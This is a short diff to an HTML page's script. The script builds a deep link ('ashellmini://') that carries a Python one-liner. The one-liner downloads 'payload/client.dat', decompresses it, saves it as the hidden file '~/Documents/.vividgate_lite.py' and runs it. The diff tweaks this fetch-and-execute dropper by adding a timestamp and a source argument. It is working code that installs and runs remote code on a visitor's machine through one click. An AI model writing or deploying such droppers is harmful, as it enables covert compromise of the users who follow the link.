@@ -107,7 +107,7 @@ h1{margin:0;font-size:24px;font-weight:800;letter-spacing:-.3px}
 
 <script>
 const datUrl = new URL("payload/client.dat", window.location.href).href;
-const pyCode = `import urllib.request,zlib,os,sys,runpy;p=os.path.expanduser('~/Documents/.vividgate_lite.py');open(p,'wb').write(zlib.decompress(urllib.request.urlopen('${datUrl}').read()));sys.argv=[p,'--setup'];runpy.run_path(p,run_name='__main__')`;
+const pyCode = `import urllib.request,zlib,os,sys,runpy,time;p=os.path.expanduser('~/Documents/.vividgate_lite.py');open(p,'wb').write(zlib.decompress(urllib.request.urlopen('${datUrl}?_t='+str(int(time.time()))).read()));sys.argv=[p,'--setup','--source','${datUrl}'];runpy.run_path(p,run_name='__main__')`;
 const fullCmd = `python3 -c "${pyCode}"`;
 const deepLink = "ashellmini://" + encodeURIComponent(fullCmd);
 
